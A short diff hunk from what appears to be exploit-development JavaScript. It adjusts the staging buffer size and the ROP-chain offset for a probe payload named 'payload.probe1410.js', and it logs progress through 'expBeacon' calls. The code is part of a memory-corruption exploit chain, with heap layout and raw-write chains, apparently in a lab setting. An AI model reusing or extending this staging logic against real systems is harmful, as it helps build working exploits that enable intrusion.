@@ -318,13 +318,17 @@ async function runDirectActions(s) {
 
   const segViews = segBufs.map((b) => new DataView(b.buffer, b.byteOffset, b.byteLength));
   const stageSize = segBufs.length * 0x1000;
-  if (stageSize < 0x23000) {
-    const msg = `stage too small (${segBufs.length} pages, need at least 35)`;
+  const isP1410 = globalThis.POC_SCRIPT === 'payload.probe1410.js';
+  const minStage = isP1410 ? 0x18000 : 0x23000;
+  if (stageSize < minStage) {
+    const msg = `stage too small (${segBufs.length} pages)`;
     logger.error('[LAB] ' + msg);
     expBeacon('EXP_FAIL', 'stage=scan|' + msg);
     return { ok: false, verdict: 'galberik: ' + msg, experimental: true, engine: 'galberik' };
   }
-  const CHAIN_OFF = Math.max(stageSize - 0x8000, 0x21100); // 0x1000 KSHIFT + 0x20000 arena + 0x100 margin
+  // Keep the ROP chain above the probe heap but leave 32KB of stage tail for
+  // large probe rounds (P1410 R2/raw-write chains need the full 0x8000 tail).
+  const CHAIN_OFF = Math.max(stageSize - 0x8000, isP1410 ? 0x10000 : 0x21100);
   logger.info(`[LAB] composite stage base=${toHex(stageBase)} segments=${segBufs.length} size=${stageSize} chainOff=0x${CHAIN_OFF.toString(16)}`);
   expBeacon('EXP_STAGE', `base=0x${stageBase.toString(16)}|segments=${segBufs.length}|size=${stageSize}|chainOff=0x${CHAIN_OFF.toString(16)}`);
   const stageSetU8 = (off, val) => {
